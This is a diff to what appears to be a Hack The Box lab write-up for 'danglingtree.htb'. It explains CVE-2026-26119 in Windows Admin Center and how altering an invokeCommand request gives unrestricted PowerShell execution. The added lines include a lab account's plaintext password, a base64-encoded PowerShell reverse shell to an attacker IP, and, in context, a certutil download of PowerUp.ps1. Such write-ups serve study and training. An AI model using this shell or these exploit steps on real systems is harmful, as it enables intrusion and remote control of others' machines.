@@ -18,6 +18,29 @@ tags: [htb, writeup, windows, incomplete]
 
 Target: `danglingtree.htb` (10.129.138.55) — add to `/etc/hosts` first.
 
+## Credentials & users found
+
+Domain: `danglingtree.htb` (DC: `dc.danglingtree.htb`)
+
+| User | Password | Source | Notes |
+| --- | --- | --- | --- |
+| `anderson.w` | `R3dT3am@Acc3ss#01` | RoE PDF in `IT` share | Foothold account (RID 2601); `Remote Management Users`; `CREATE_CHILD` on `_msdcs` ADIDNS |
+| `guest` | *(blank)* | Anonymous SMB | Reads `IT`/`IPC$` shares that null auth could not |
+| `svc_mail` | — | RID brute | Service account; likely Kerberoastable; owns `MailService.exe` (port 17017) |
+| `jake.h` | — | RID brute | — |
+| `noah.b` | — | RID brute | — |
+| `alex.o` | — | RID brute | — |
+
+Progress checklist:
+
+- [ ] `anderson.w` — password recovered (`R3dT3am@Acc3ss#01`), validated on SMB/LDAP
+- [ ] `guest` — anonymous/guest SMB access confirmed
+- [ ] `svc_mail` — crack Kerberoast hash / find password
+- [ ] `jake.h` — password unknown
+- [ ] `noah.b` — password unknown
+- [ ] `alex.o` — password unknown
+- [ ] Administrator / Domain Admin — objective (OBJ-01), not yet reached
+
 ## nmap
 
 ```bash
@@ -126,6 +149,34 @@ WAC runs on 6600 and exposes a PowerShell API: `POST /api/services/WinREST/Power
 > Windows Admin Center is a browser-based .NET/Kestrel management gateway that exposes REST endpoints for privileged actions. The `.../PowerShell/nodes/<node>/invokeCommand` endpoint runs PowerShell on the managed node — that authenticated code-execution endpoint is what we abuse here (each request re-sends the `WAC-SESSION` cookie + anti-forgery/`x-xsrf-token`, so keep them intact when replaying).
 > The full CVE-2026-26119 (Andrea Pierini / Semperis, patched Feb 2026) chains this with **authentication reflection**: a low-priv user coerces machine auth (e.g. DCOM/ADCSCoerce on a WAC+AD CS host) and reflects it back to WAC for `NT AUTHORITY\SYSTEM` -> a Golden Certificate. Kestrel didn't enforce EPA/channel binding, so reflection worked (Server 2025 / 11 24H2 enforce EPA via HTTP.SYS natively — hence `ACCESS DENIED` there). Fix: CBT enforced in HTTP.SYS (CVE-2026-20929, Jan 2026) + WAC `HttpServerChannelBindProperty` (CVE-2026-26119, Feb 2026). Mitigation short of patching was uninstalling WAC.
 > On this box we only use the authenticated RCE half; the privesc to Administrator goes via the separate ADIDNS/cert path below. Ref: [Semperis write-up](https://www.semperis.com/blog/what-you-need-to-know-windows-admin-center-remote-privilege-escalation-cve-2026-26119/).
+
+#### How CVE-2026-26119 works
+
+| Field | Value (NVD / MSRC) |
+| --- | --- |
+| Description | *"Improper authentication in Windows Admin Center allows an authorized attacker to elevate privileges over a network."* |
+| CWE | CWE-287 (Improper Authentication) |
+| CVSS 3.1 | 8.8 HIGH — `CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H` |
+| Affected | Windows Admin Center 1809.0 ≤ version < 2.6.4 |
+| Fixed in | WAC 2.6.4 (release 2511, Dec 2025); published 2026-02-17 |
+| Credit | Andrea Pierini (Semperis) |
+
+**The component.** Windows Admin Center is a browser-based management gateway built on .NET / Kestrel. It listens on HTTPS (6600 here) and exposes REST endpoints that perform privileged actions on the machines it manages ("nodes"). The gateway itself runs as a high-privileged service (`NT AUTHORITY\SYSTEM` / the gateway service account), so anything that reaches its back-end runs above the calling user.
+
+**The flaw (full chain — what Microsoft patched).** Kestrel did **not enforce Extended Protection for Authentication (EPA / channel binding)** on the WAC listener. Without channel binding, a Windows authentication exchange isn't tied to the TLS channel it arrived on, so an attacker can **reflect** authentication:
+
+1. A low-privileged user coerces a machine/service account to authenticate outbound (e.g. DCOM or AD CS coercion against a host that runs both WAC and AD CS).
+2. That inbound NTLM/Negotiate auth is **relayed/reflected back into the WAC gateway**. Because WAC never checked that the auth was bound to its own TLS channel, it accepts it as a legitimate login.
+3. The reflected session authenticates as the high-privileged gateway identity (up to `SYSTEM`), letting the attacker drive privileged WAC actions — e.g. request a **Golden Certificate** from the integrated CA for full domain compromise.
+
+This is why it's classed as **improper authentication / elevation of privilege**, not "just" code execution: the server trusts an authentication it should have rejected.
+
+**The half used on this box (authenticated RCE).** DanglingTree hands you a valid low-priv login (`anderson.w`), so the reflection step isn't needed. We abuse the already-authenticated privileged endpoint directly:
+
+- `POST /api/services/WinREST/PowerShell/nodes/<node>/invokeCommand` runs PowerShell on the node via the gateway service account.
+- The UI wraps this in **JEA + RBAC** (a constrained PowerShell endpoint and a role check), but those gates are enforced client-side / by header & body fields the client sets — so changing the `x-ms-sme-jea-endpoint` header to the default full-language endpoint and emptying the RBAC-gated `module` makes the gateway run arbitrary `script` with its own privileges. That's the missing server-side authorization the fix closes.
+
+**Why it failed on patched hosts.** Server 2025 / Windows 11 24H2 enforce EPA in HTTP.SYS natively, so the reflection step returns `ACCESS DENIED` there. Microsoft's fixes: CBT enforced in HTTP.SYS (CVE-2026-20929, Jan 2026) and WAC's own `HttpServerChannelBindProperty` (this CVE, Feb 2026). Short-term mitigation before patching was uninstalling WAC.
 
 Log into 'https://danglingtree.htb:6600/' as `DANGLINGTREE\anderson.w`, open the `dc` node's PowerShell, run any command so the proxy captures the request, then send it to Replay/Repeater. Three edits turn it into unrestricted RCE:
 
@@ -270,7 +321,12 @@ Port 6600 is the Windows Admin Center (WAC) gateway — the browser entry point 
 
 ![[Pasted image 20261213180316.png]]
 
+https://www.cve.org/CVERecord?id=CVE-2026-26119
+https://github.com/r3vpwnx/CVE-2026-26119/blob/main/README.md
+
 Open the `dc` node's PowerShell and run any command through a proxy (Caido/Burp). We can capture the `POST .../invokeCommand` request and adjust the payload — swap the JEA header, empty the module, and drop our command in `script` — to turn it into RCE. Full request details in the [Foothold section](#shell-on-the-dc-via-windows-admin-center-port-6600).
+
+
 ![[Pasted image 20261127020049.png]]
 
 ### Catching the shell
@@ -282,9 +338,10 @@ nc -lvp 1337
 
 ![[Pasted image 20261213232631.png]]
 
+~~~powershell
 
-
-
+powershell -e JABjAGwAaQBlAG4AdAAgAD0AIABOAGUAdwAtAE8AYgBqAGUAYwB0ACAAUwB5AHMAdABlAG0ALgBOAGUAdAAuAFMAbwBjAGsAZQB0AHMALgBUAEMAUABDAGwAaQBlAG4AdAAoACIAMQAwAC4AMQAwAC4AMQA1AC4AMgAzADEAIgAsADEAMwAzADMAKQA7ACQAcwB0AHIAZQBhAG0AIAA9ACAAJABjAGwAaQBlAG4AdAAuAEcAZQB0AFMAdAByAGUAYQBtACgAKQA7AFsAYgB5AHQAZQBbAF0AXQAkAGIAeQB0AGUAcwAgAD0AIAAwAC4ALgA2ADUANQAzADUAfAAlAHsAMAB9ADsAdwBoAGkAbABlACgAKAAkAGkAIAA9ACAAJABzAHQAcgBlAGEAbQAuAFIAZQBhAGQAKAAkAGIAeQB0AGUAcwAsACAAMAAsACAAJABiAHkAdABlAHMALgBMAGUAbgBnAHQAaAApACkAIAAtAG4AZQAgADAAKQB7ADsAJABkAGEAdABhACAAPQAgACgATgBlAHcALQBPAGIAagBlAGMAdAAgAC0AVAB5AHAAZQBOAGEAbQBlACAAUwB5AHMAdABlAG0ALgBUAGUAeAB0AC4AQQBTAEMASQBJAEUAbgBjAG8AZABpAG4AZwApAC4ARwBlAHQAUwB0AHIAaQBuAGcAKAAkAGIAeQB0AGUAcwAsADAALAAgACQAaQApADsAJABzAGUAbgBkAGIAYQBjAGsAIAA9ACAAKABpAGUAeAAgACQAZABhAHQAYQAgADIAPgAmADEAIAB8ACAATwB1AHQALQBTAHQAcgBpAG4AZwAgACkAOwAkAHMAZQBuAGQAYgBhAGMAawAyACAAPQAgACQAcwBlAG4AZABiAGEAYwBrACAAKwAgACIAUABTACAAIgAgACsAIAAoAHAAdwBkACkALgBQAGEAdABoACAAKwAgACIAPgAgACIAOwAkAHMAZQBuAGQAYgB5AHQAZQAgAD0AIAAoAFsAdABlAHgAdAAuAGUAbgBjAG8AZABpAG4AZwBdADoAOgBBAFMAQwBJAEkAKQAuAEcAZQB0AEIAeQB0AGUAcwAoACQAcwBlAG4AZABiAGEAYwBrADIAKQA7ACQAcwB0AHIAZQBhAG0ALgBXAHIAaQB0AGUAKAAkAHMAZQBuAGQAYgB5AHQAZQAsADAALAAkAHMAZQBuAGQAYgB5AHQAZQAuAEwAZQBuAGcAdABoACkAOwAkAHMAdAByAGUAYQBtAC4ARgBsAHUAcwBoACgAKQB9ADsAJABjAGwAaQBlAG4AdAAuAEMAbABvAHMAZQAoACkA
+~~~
 
 ### PowerUP.ps1
 
@@ -292,8 +349,6 @@ nc -lvp 1337
 bash
 certutil -urlcache -split -f "http://10.10.15.231:8000/PowerUp.ps1" PowerUp.ps1
 ```
-
-
 
 
 ### MailService discovery through the Sliver CLI
